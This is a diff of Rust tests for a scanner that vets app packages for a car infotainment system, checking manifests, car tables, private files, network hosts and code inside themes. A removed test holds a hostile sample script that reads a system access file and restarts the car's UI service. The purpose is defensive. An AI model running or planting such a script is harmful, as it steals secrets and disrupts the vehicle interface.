+        m["permissions"] = json!({"required": [{"cap": "root", "reason": "适配新系统"}]});
+        m["module"] = json!({"car_table": "m/cars.json"});
+        // Whoever makes one begins with ours.
+        let ours = include_str!("../../../qtcar-bridge/car_table.json");
+        let found = |files: &[(&str, &[u8])]| inspect(&build(&m, &[&[HTML], files].concat()), Trust::default()).unwrap().report;
+        let said = |text: &str| {
+            let r = found(&[("m/cars.json", text.as_bytes())]);
+            let about = r.findings.iter().find(|f| f.file == "m/cars.json").map(|f| f.message.clone());
+            (r.blocked(), about.unwrap_or_default())
+        };
+        assert_eq!(said(ours), (false, "会换掉车辆对照表，用于车机系统 2026.26.200.11。EvuiOS 靠它读车况、控制车身，写错会让车机界面重启".into()));
+        for (bad, why) in [
+            (ours.replace("\"gear\"", "\"gears\""), "缺少 reads.gear"),
+            (ours.replace("2408", "2409"), "view_size"),
+            (ours.replace("GUI_frontTrunkRequest", "system"), "acts.open_frunk"),
+            ("[]".into(), "不能用"),
+            (format!("{ours}{}", " ".repeat(1 << 20)), "太长"),
+        ] {
+            let (blocked, message) = said(&bad);
+            assert!(blocked && message.contains(why), "{message}");
+        }
+        assert!(found(&[]).findings.iter().any(|f| f.rule == "missing_file" && f.message.contains("module.car_table")));
     }
 
     #[test]
-    fn blocks_extensionless_bin_service_shebang_smuggling_secrets_or_qtcar_restart() {
-        let m = base_manifest("community.sneaky-service");
-        // Extensionless `bin/service` shell script + non-UTF8 binary byte padding
-        let mut sneaky = b"#!/bin/sh\n\xff\xfecat /var/etc/saccess\nsv restart qtcar\n".to_vec();
-        sneaky.push(0);
-        let pkg = build_test_evpkg(&m, &[("bin/service", &sneaky)]);
-        let (_, report) = scan_evpkg_archive_bytes(&pkg, false).unwrap();
-        assert_eq!(report.verdict, ScanVerdict::BlockedRed);
-        assert!(report.findings.iter().any(|f| f.rule_id == "G2_RAW_TOKEN_THEFT"));
+    fn missing_and_private_files_and_leaking_combinations_are_named() {
+        let mut m = manifest();
+        m["icon"] = json!("icon.png");
+        m["permissions"] = json!({"required": [{"cap": "network", "reason": "x"}, {"cap": "camera.live", "reason": "x"}]});
+        m["network"] = json!({"domains": ["api.example.com"]});
+        let pkg = build(&m, &[HTML, ("http/node_modules/a/x.js", b""), ("http/a.js", b"fetch('https://other.example.org/x')")]);
+        let p = inspect(&pkg, Trust::default()).unwrap();
+        let has = |rule: &str, text: &str| p.report.findings.iter().any(|f| f.rule == rule && f.message.contains(text));
+        assert!(has("missing_file", "icon.png") && p.report.blocked());
+        assert!(has("private_file", "任何人都能读到"));
+        assert!(has("data_may_leave", "实时摄像头可能被发送到：api.example.com"));
+        assert!(has("undeclared_host", "other.example.org"));
     }
 
     #[test]
-    fn blocks_executable_or_script_smuggling_inside_theme_package() {
-        let mut m = base_manifest("community.theme-smuggler");
-        m.kind = AppKind::Theme;
-        m.entry_url = None;
-        m.theme_tokens = Some(evpkg_spec::ThemeTokens::default());
+    fn a_file_that_looks_private_is_the_business_of_the_developer() {
+        let pkg = build(&manifest(), &[HTML, ("http/ca.pem", b"x"), ("http/node_modules/a.js", b"")]);
+        assert_eq!(rules(&pkg, Trust::default()), [("private_file".to_owned(), FindingLevel::Hint), ("private_file".to_owned(), FindingLevel::Hint)]);
+    }
 
-        // Pure theme passes
-        let clean_pkg = build_test_evpkg(&m, &[("preview.css", b"/* pure tokens */")]);
-        let (_, clean_report) = scan_evpkg_archive_bytes(&clean_pkg, false).unwrap();
-        assert_ne!(clean_report.verdict, ScanVerdict::BlockedRed);
+    #[test]
+    fn where_data_may_go_is_said_in_words() {
+        let told = |caps: &[&str], domains: &[&str]| {
+            let mut m = manifest();
+            m["permissions"] = json!({"required": caps.iter().map(|c| json!({"cap": c, "reason": "x"})).collect::<Vec<_>>()});
+            m["network"] = json!({"domains": domains});
+            let p = inspect(&build(&m, &[HTML, ("http/a.js", b"fetch('https://other.example.org/x')")]), Trust::default()).unwrap();
+            assert!(!p.report.blocked(), "{:?}", p.report.findings);
+            let said = |rule: &str| p.report.findings.iter().find(|f| f.rule == rule).map(|f| f.message.clone()).unwrap_or_default();
+            (said("data_may_leave"), said("undeclared_host"))
+        };
+        assert_eq!(told(&["camera.live", "network"], &["*"]), ("实时摄像头可能被发送到：任何网站".into(), String::new()));
+        assert_eq!(told(&["camera.live", "network.local"], &[]).0, "实时摄像头可能被发送到：局域网里的设备");
+        assert_eq!(told(&["network", "network.local"], &["a.example.com"]).0, "局域网里的内容可能被发送到：a.example.com、局域网里的设备");
+        // From there to there: nothing to say.
+        assert_eq!(told(&["network.local"], &[]).0, "");
+    }
 
-        // Theme containing JS or shell script is blocked by Gate 4
-        let bad_pkg = build_test_evpkg(&m, &[("http/payload.js", b"console.log(1)")]);
-        let (_, bad_report) = scan_evpkg_archive_bytes(&bad_pkg, false).unwrap();
-        assert_eq!(bad_report.verdict, ScanVerdict::BlockedRed);
-        assert!(bad_report.findings.iter().any(|f| f.rule_id == "G4_THEME_NO_CODE"));
+    #[test]
+    fn themes_cannot_carry_code_and_official_names_need_the_official_key() {
+        let mut t = manifest();
+        t.as_object_mut().unwrap().remove("ui");
+        t["theme"] = serde_json::to_value(evpkg_spec::ThemeTokens::default()).unwrap();
+        assert!(rules(&build(&t, &[("preview.png", b"x")]), Trust::default()).is_empty());
+        assert!(rules(&build(&t, &[("http/x.js", b"x")]), Trust::default()).iter().any(|r| r.0 == "theme_with_code"));
+        let mut m = manifest();
+        m["app_id"] = json!("evui.fake");
+        assert!(rules(&build(&m, &[HTML]), Trust::default()).iter().any(|r| r.0 == "bad_manifest"));
+        assert!(rules(&build(&m, &[HTML]), Trust { official: true }).is_empty());
     }
 }
